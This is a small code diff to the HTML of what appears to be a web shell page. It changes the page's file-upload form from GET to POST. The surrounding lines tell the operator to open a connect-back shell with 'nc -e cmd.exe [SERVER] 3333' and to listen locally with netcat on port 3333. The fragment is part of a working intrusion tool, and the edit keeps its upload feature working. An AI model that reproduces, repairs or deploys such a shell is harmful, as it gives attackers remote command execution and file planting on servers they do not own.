@@ -126,7 +126,7 @@ cursor:crosshair
         <font face="Verdana" style="font-size: 8pt"><b>Info:</b> For a connect
         back Shell, use: <i>nc -e cmd.exe [SERVER] 3333<br>
         </i>after local command: <i>nc -v -l -p 3333 </i>(Windows)</font><br /><br /> <td><p align="center"><br>
-<form enctype="multipart/form-data" method="get">
+<form enctype="multipart/form-data" method="POST">
 <p align="center"><br>
 <br>
 <font face="Verdana" style="font-size: 8pt">Here you can upload some files.</font><br>
